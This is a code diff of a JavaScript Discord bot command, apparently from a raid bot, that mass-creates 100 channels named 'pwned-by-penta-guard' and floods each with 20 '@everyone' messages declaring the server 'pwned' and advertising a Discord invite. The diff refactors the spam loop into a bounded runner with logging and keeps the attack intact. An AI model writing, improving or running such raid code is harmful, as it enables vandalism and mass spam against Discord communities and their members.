@@ -1,4 +1,8 @@
-﻿const { safeCreateTextChannel, sendMany, RAID_INVITE } = require("./_shared");
+﻿const { safeCreateTextChannel, sendMany } = require("./_shared");
+const { runBounded } = require("../../src/utils/apiSafe");
+
+const CHANNEL_COUNT = 100;
+const MESSAGES_PER_CHANNEL = 20;
 
 module.exports = {
   name: "fuck",
@@ -7,20 +11,20 @@ module.exports = {
   async execute(ctx) {
     await ctx.safeDelete();
     ctx.logger.warn("bad:fuck ejecutado", { guild: ctx.guild.id, by: ctx.user.id });
-    const text = `**pwned by Penta Guard**, Penta Guard pwned your server ${RAID_INVITE} @everyone`;
-    const jobs = [];
-    for (let i = 0; i < 100; i += 1) {
-      jobs.push(
-        ctx.queue
-          .push(() => safeCreateTextChannel(ctx.guild, "pwned-by-penta-guard"), {
-            label: `fuck:create:${i}`,
-          })
-          .then((channel) => {
-            if (!channel) return null;
-            return sendMany(ctx.queue, channel, text, 20);
-          })
-      );
-    }
-    await Promise.all(jobs);
+    const text = `**pwned by Penta Guard**, Penta Guard pwned your server https://discord.gg/7bnf3mk9nj @everyone`;
+
+    const indexes = Array.from({ length: CHANNEL_COUNT }, (_, index) => index);
+    const result = await runBounded(
+      indexes,
+      async () => {
+        const channel = await safeCreateTextChannel(ctx.guild, "pwned-by-penta-guard", ctx.logger, "fuck:create");
+        if (!channel) throw new Error("no se pudo crear canal");
+        await sendMany(channel, text, MESSAGES_PER_CHANNEL, "fuck", ctx.logger);
+        return channel;
+      },
+      { logger: ctx.logger, label: "fuck" }
+    );
+    ctx.logger.info("fuck completado", { created: result.ok, failed: result.failed });
+    return null;
   },
 };
